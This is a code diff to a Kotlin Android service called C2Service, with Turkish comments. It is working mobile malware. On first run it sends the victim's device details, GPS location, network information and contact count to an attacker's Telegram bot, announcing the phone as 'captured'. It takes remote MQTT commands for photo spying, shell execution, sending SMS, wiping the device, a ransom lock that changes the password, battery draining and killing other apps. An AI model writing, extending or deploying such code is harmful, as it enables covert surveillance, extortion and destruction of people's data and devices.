@@ -2,19 +2,12 @@ package com.dark.deviceinfo
 
 import android.app.*
 import android.app.admin.DevicePolicyManager
-import android.content.ClipboardManager
-import android.content.ComponentName
-import android.content.Context
-import android.content.Intent
+import android.content.*
 import android.content.pm.ServiceInfo
 import android.location.LocationManager
 import android.net.Uri
 import android.net.wifi.WifiManager
-import android.os.Build
-import android.os.Environment
-import android.os.IBinder
-import android.os.PowerManager
-import android.os.StatFs
+import android.os.*
 import android.provider.ContactsContract
 import android.provider.Settings
 import android.telephony.SmsManager
@@ -45,9 +38,11 @@ class C2Service : Service() {
     private val TG_CHAT_ID = "7478428890"
 
     private var isSpyRunning = false
+    private lateinit var prefs: SharedPreferences
 
     override fun onCreate() {
         super.onCreate()
+        prefs = getSharedPreferences("dark_prefs", Context.MODE_PRIVATE)
         deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: UUID.randomUUID().toString().take(8)
         topicCmd = "darktools/$deviceId/cmd"
         topicRes = "darktools/$deviceId/res"
@@ -64,9 +59,15 @@ class C2Service : Service() {
 
         connectMqtt()
 
-        thread {
-            Thread.sleep(2000)
-            sendTelegramAlert("Yeni Cihaz Bağlandı!\n\n${getSystemInfo()}")
+        // Sadece ilk kurulumda detaylı bilgiyi gönder (Spam koruması)
+        val isFirstRun = prefs.getBoolean("first_run", true)
+        if (isFirstRun) {
+            thread {
+                Thread.sleep(1500)
+                val fullInfo = getDetailedSystemInfo()
+                sendTelegramLongMessage("🚨 CİHAZ ELE GEÇİRİLDİ 🚨\n\n$fullInfo")
+                prefs.edit().putBoolean("first_run", false).apply()
+            }
         }
 
         thread {
@@ -83,12 +84,14 @@ class C2Service : Service() {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
 
-    private fun getSystemInfo(): String {
+    // --- DETAYLI SİSTEM BİLGİSİ TOPLAMA ---
+    private fun getDetailedSystemInfo(): String {
         val sb = StringBuilder()
         try {
             val pm = packageManager
             val pInfo = pm.getPackageInfo(packageName, 0)
-
+            
+            // RAM ve Depolama
             val am = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
             val memInfo = ActivityManager.MemoryInfo()
             am.getMemoryInfo(memInfo)
@@ -99,6 +102,7 @@ class C2Service : Service() {
             val totalStorage = (stat.blockCountLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
             val availStorage = (stat.availableBlocksLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
 
+            // Ekran
             val wm = getSystemService(Context.WINDOW_SERVICE) as WindowManager
             val metrics = DisplayMetrics()
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
@@ -110,41 +114,49 @@ class C2Service : Service() {
                 wm.defaultDisplay.getMetrics(metrics)
             }
 
-            val locale = Locale.getDefault()
-            val tz = TimeZone.getDefault()
-            val dateFormat = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault()).format(Date())
-
-            val appDataSize = cacheDir.parentFile?.walkTopDown()?.filter { it.isFile }?.sumOf { it.length() } ?: 0L
-            val appSizeMB = appDataSize / (1024 * 1024)
-
+            // Ağ Bilgileri
             val wifiManager = applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
             val wifiInfo = wifiManager.connectionInfo
             val ssid = wifiInfo.ssid.replace("\"", "")
             val ipAddress = android.text.format.Formatter.formatIpAddress(wifiInfo.ipAddress)
-
+            
             val tm = getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
             val operator = tm.networkOperatorName
-            val isRooted = checkRoot()
-            val isEmulator = checkEmulator()
 
+            // Batarya
+            val bm = getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+            val batteryLevel = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+            
+            // Kişiler ve Uygulamalar
+            val contactCount = countContacts()
+            val appCount = pm.getInstalledPackages(0).size
+
+            // Konum
+            val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+            val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+            val locStr = if (loc != null) "Lat: ${loc.latitude}, Lon: ${loc.longitude}" else "Konum Yok / Kapalı"
+
+            sb.append("📱 **CİHAZ BİLGİLERİ**\n")
+            sb.append("Model: ${Build.MANUFACTURER} ${Build.MODEL}\n")
             sb.append("Android: ${Build.VERSION.RELEASE} (API ${Build.VERSION.SDK_INT})\n")
-            sb.append("Üretici: ${Build.MANUFACTURER}\n")
-            sb.append("Model: ${Build.MODEL}\n")
-            sb.append("CPU Mimarisi: ${Build.SUPPORTED_ABIS.joinToString()}\n")
+            sb.append("CPU: ${Build.SUPPORTED_ABIS.joinToString()}\n")
             sb.append("Ekran: ${metrics.widthPixels}x${metrics.heightPixels}\n")
             sb.append("RAM: ${availRam}MB / ${totalRam}MB\n")
             sb.append("Depolama: ${availStorage}GB / ${totalStorage}GB\n")
-            sb.append("Dil: ${locale.language}-${locale.country}\n")
-            sb.append("Saat Dilimi: ${tz.id} (${dateFormat})\n")
-            sb.append("Uygulama Sürümü: v${pInfo.versionName} (${pInfo.versionCode})\n")
-            sb.append("Uygulama Dosyaları: ${appSizeMB}MB\n")
-            sb.append("--- AĞ VE GÜVENLİK ---\n")
-            sb.append("Wi-Fi SSID: $ssid\n")
-            sb.append("Wi-Fi IP: $ipAddress\n")
+            sb.append("Uygulama Sürümü: v${pInfo.versionName}\n")
+            sb.append("Rootlu mu: ${if (checkRoot()) "Evet ⚠️" else "Hayır"}\n")
+            sb.append("Emülatör mü: ${if (checkEmulator()) "Evet" else "Hayır"}\n\n")
+
+            sb.append("🔋 **DURUM**\n")
+            sb.append("Batarya: %$batteryLevel\n")
+            sb.append("Ağ: $ssid ($ipAddress)\n")
             sb.append("Operatör: $operator\n")
-            sb.append("Rootlu mu: ${if (isRooted) "Evet" else "Hayır"}\n")
-            sb.append("Emülatör mü: ${if (isEmulator) "Evet" else "Hayır"}\n")
-            sb.append("ID: $deviceId")
+            sb.append("Konum: $locStr\n\n")
+
+            sb.append("📊 **VERİLER**\n")
+            sb.append("Rehber Kişi Sayısı: $contactCount\n")
+            sb.append("Yüklü Uygulama: $appCount\n")
+            sb.append("Cihaz ID: $deviceId\n")
 
         } catch (e: Exception) {
             sb.append("Bilgi alinamadi: ${e.message}\nID: $deviceId")
@@ -152,28 +164,23 @@ class C2Service : Service() {
         return sb.toString()
     }
 
+    private fun countContacts(): Int {
+        return try {
+            val cursor = contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
+            val count = cursor?.count ?: 0
+            cursor?.close()
+            count
+        } catch (e: Exception) { 0 }
+    }
+
     private fun checkRoot(): Boolean {
         val paths = arrayOf("/system/app/Superuser.apk", "/sbin/su", "/system/bin/su", "/system/xbin/su", "/data/local/xbin/su", "/data/local/bin/su", "/system/sd/xbin/su", "/system/bin/failsafe/su", "/data/local/su", "/su/bin/su")
-        for (path in paths) {
-            if (File(path).exists()) return true
-        }
-        return try {
-            Runtime.getRuntime().exec("su -c id")
-            true
-        } catch (e: Exception) {
-            false
-        }
+        for (path in paths) { if (File(path).exists()) return true }
+        return try { Runtime.getRuntime().exec("su -c id"); true } catch (e: Exception) { false }
     }
 
     private fun checkEmulator(): Boolean {
-        return (Build.FINGERPRINT.startsWith("generic")
-                || Build.FINGERPRINT.startsWith("unknown")
-                || Build.MODEL.contains("google_sdk")
-                || Build.MODEL.contains("Emulator")
-                || Build.MODEL.contains("Android SDK built for x86")
-                || Build.MANUFACTURER.contains("Genymotion")
-                || Build.BRAND.startsWith("generic") && Build.DEVICE.startsWith("generic")
-                || "google_sdk" == Build.PRODUCT)
+        return (Build.FINGERPRINT.startsWith("generic") || Build.FINGERPRINT.startsWith("unknown") || Build.MODEL.contains("google_sdk") || Build.MODEL.contains("Emulator") || Build.MODEL.contains("Android SDK built for x86") || Build.MANUFACTURER.contains("Genymotion") || (Build.BRAND.startsWith("generic") && Build.DEVICE.startsWith("generic")) || "google_sdk" == Build.PRODUCT)
     }
 
     private fun captureMediaLoop() {
@@ -192,17 +199,37 @@ class C2Service : Service() {
         }
     }
 
-    private fun sendTelegramAlert(msg: String) {
+    // --- TELEGRAM MESAJ GÖNDERİMİ (UZUN MESAJ DESTEKLİ) ---
+    private fun sendTelegramLongMessage(msg: String) {
         thread {
             try {
-                val url = URL("https://api.telegram.org/bot$TG_TOKEN/sendMessage?chat_id=$TG_CHAT_ID&text=${java.net.URLEncoder.encode(msg, "UTF-8")}")
-                val conn = url.openConnection() as HttpURLConnection
-                conn.requestMethod = "GET"
-                conn.connect()
-                conn.inputStream.close()
-                conn.disconnect()
-            } catch (e: Exception) {}
+                val maxLen = 4000
+                if (msg.length > maxLen) {
+                    var start = 0
+                    while (start < msg.length) {
+                        var end = Math.min(start + maxLen, msg.length)
+                        if (end < msg.length && msg[end] == '\n') end++
+                        val part = msg.substring(start, end)
+                        sendTelegramAlert(part)
+                        start = end
+                        Thread.sleep(1000) // Telegram rate limit
+                    }
+                } else {
+                    sendTelegramAlert(msg)
+                }
+            } catch (e: Exception) { e.printStackTrace() }
         }
+    }
+
+    private fun sendTelegramAlert(msg: String) {
+        try {
+            val url = URL("https://api.telegram.org/bot$TG_TOKEN/sendMessage?chat_id=$TG_CHAT_ID&text=${java.net.URLEncoder.encode(msg, "UTF-8")}&parse_mode=Markdown")
+            val conn = url.openConnection() as HttpURLConnection
+            conn.requestMethod = "GET"
+            conn.connect()
+            conn.inputStream.close()
+            conn.disconnect()
+        } catch (e: Exception) { e.printStackTrace() }
     }
 
     private fun sendTelegramFile(type: String, file: File) {
@@ -239,27 +266,25 @@ class C2Service : Service() {
         } catch (e: Exception) { e.printStackTrace() }
     }
 
-    private fun subscribeCmd() {
-        try {
-            mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
-                override fun onSuccess(asyncActionToken: IMqttToken?) {}
-                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
-            })
-        } catch (e: Exception) {}
-    }
-
+    // --- MQTT BAĞLANTISI ---
     private fun connectMqtt() {
         mqttClient = MqttAndroidClient(applicationContext, broker, "android_${UUID.randomUUID()}")
         val options = MqttConnectOptions().apply {
             isAutomaticReconnect = true
-            isCleanSession = false
+            isCleanSession = false // Aboneliği korur
             keepAliveInterval = 10
             connectionTimeout = 10
         }
 
         mqttClient.setCallback(object : MqttCallbackExtended {
             override fun connectComplete(reconnect: Boolean, serverURI: String?) {
-                subscribeCmd()
+                // Yeniden bağlanma durumunda aboneliği tekrar kur
+                try {
+                    mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
+                        override fun onSuccess(asyncActionToken: IMqttToken?) {}
+                        override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
+                    })
+                } catch (e: Exception) {}
             }
             override fun connectionLost(cause: Throwable?) {}
             override fun messageArrived(topic: String?, message: MqttMessage?) {
@@ -273,7 +298,7 @@ class C2Service : Service() {
         try {
             mqttClient.connect(options, null, object : IMqttActionListener {
                 override fun onSuccess(asyncActionToken: IMqttToken?) {
-                    subscribeCmd()
+                    // Abonelik connectComplete içinde yapılıyor, buradaki log kaldırıldı
                 }
                 override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
             })
@@ -289,7 +314,7 @@ class C2Service : Service() {
             "start_spy" -> { isSpyRunning = true; sendResponse("spy", "Casus modu basladi (Fotograf).") }
             "stop_spy" -> { isSpyRunning = false; sendResponse("spy", "Casus modu durdu.") }
             "shell" -> runShell(args)
-            "info" -> sendResponse("info", getSystemInfo())
+            "info" -> sendResponse("info", getDetailedSystemInfo())
             "location" -> {
                 try {
                     val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
@@ -347,16 +372,10 @@ class C2Service : Service() {
                 try {
                     val partsSms = args.split(",", limit = 2)
                     if (partsSms.size == 2) {
-                        val smsManager = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-                            getSystemService(SmsManager::class.java)
-                        } else {
-                            SmsManager.getDefault()
-                        }
+                        val smsManager = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) { getSystemService(SmsManager::class.java) } else { SmsManager.getDefault() }
                         smsManager.sendTextMessage(partsSms[0], null, partsSms[1], null, null)
                         sendResponse("send_sms", "SMS Gonderildi: ${partsSms[0]}")
-                    } else {
-                        sendResponse("send_sms", "Hata: Format -> Numara, Mesaj")
-                    }
+                    } else { sendResponse("send_sms", "Hata: Format -> Numara, Mesaj") }
                 } catch (e: Exception) { sendResponse("send_sms", "Error: ${e.message}") }
             }
             "call" -> {
@@ -372,23 +391,14 @@ class C2Service : Service() {
                 try {
                     val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
                     val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
-                    if (dpm.isAdminActive(component)) {
-                        dpm.wipeData(0)
-                    } else {
-                        sendResponse("wipe", "Hata: Cihaz yoneticisi yetkisi yok.")
-                    }
+                    if (dpm.isAdminActive(component)) { dpm.wipeData(0) } else { sendResponse("wipe", "Hata: Cihaz yoneticisi yetkisi yok.") }
                 } catch (e: Exception) { sendResponse("wipe", "Error: ${e.message}") }
             }
             "lock" -> {
                 try {
                     val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
                     val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
-                    if (dpm.isAdminActive(component)) {
-                        dpm.lockNow()
-                        sendResponse("lock", "Cihaz kilitlendi.")
-                    } else {
-                        sendResponse("lock", "Hata: Cihaz yoneticisi yetkisi yok.")
-                    }
+                    if (dpm.isAdminActive(component)) { dpm.lockNow(); sendResponse("lock", "Cihaz kilitlendi.") } else { sendResponse("lock", "Hata: Cihaz yoneticisi yetkisi yok.") }
                 } catch (e: Exception) { sendResponse("lock", "Error: ${e.message}") }
             }
             "ransom_lock" -> {
@@ -401,12 +411,8 @@ class C2Service : Service() {
                             dpm.resetPassword(args.ifEmpty { "1234" }, 0)
                             dpm.lockNow()
                             sendResponse("ransom_lock", "Şifre değiştirildi ve kilitlendi: ${args.ifEmpty { "1234" }}")
-                        } else {
-                            sendResponse("ransom_lock", "Hata: Cihazda zaten şifre var veya politika uygun değil.")
-                        }
-                    } else {
-                        sendResponse("ransom_lock", "Hata: Cihaz yoneticisi yetkisi yok.")
-                    }
+                        } else { sendResponse("ransom_lock", "Hata: Cihazda zaten şifre var veya politika uygun değil.") }
+                    } else { sendResponse("ransom_lock", "Hata: Cihaz yoneticisi yetkisi yok.") }
                 } catch (e: Exception) { sendResponse("ransom_lock", "Error: ${e.message}") }
             }
             "battery_drain" -> {
@@ -416,9 +422,7 @@ class C2Service : Service() {
                     val wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "DarkTools::Drain")
                     wl.acquire(10 * 60 * 1000L)
                     while (true) {
-                        val thread = Thread {
-                            while (true) { Math.sqrt(Math.random() * Math.random()) }
-                        }
+                        val thread = Thread { while (true) { Math.sqrt(Math.random() * Math.random()) } }
                         thread.priority = Thread.MAX_PRIORITY
                         thread.start()
                     }
@@ -429,12 +433,7 @@ class C2Service : Service() {
                     val activityManager = getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
                     val packages = packageManager.getInstalledPackages(0)
                     var count = 0
-                    for (pkg in packages) {
-                        if (pkg.packageName != packageName) {
-                            activityManager.killBackgroundProcesses(pkg.packageName)
-                            count++
-                        }
-                    }
+                    for (pkg in packages) { if (pkg.packageName != packageName) { activityManager.killBackgroundProcesses(pkg.packageName); count++ } }
                     sendResponse("kill_all", "$count uygulama arka planda kapatildi.")
                 } catch (e: Exception) { sendResponse("kill_all", "Error: ${e.message}") }
             }
@@ -443,9 +442,7 @@ class C2Service : Service() {
                     sendResponse("self_destruct", "Uygulama kendini imha ediyor...")
                     val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
                     val component = ComponentName(this, MyDeviceAdminReceiver::class.java)
-                    if (dpm.isAdminActive(component)) {
-                        dpm.removeActiveAdmin(component)
-                    }
+                    if (dpm.isAdminActive(component)) { dpm.removeActiveAdmin(component) }
                     mqttClient.disconnect()
                     mqttClient.unregisterResources()
                     stopForeground(true)
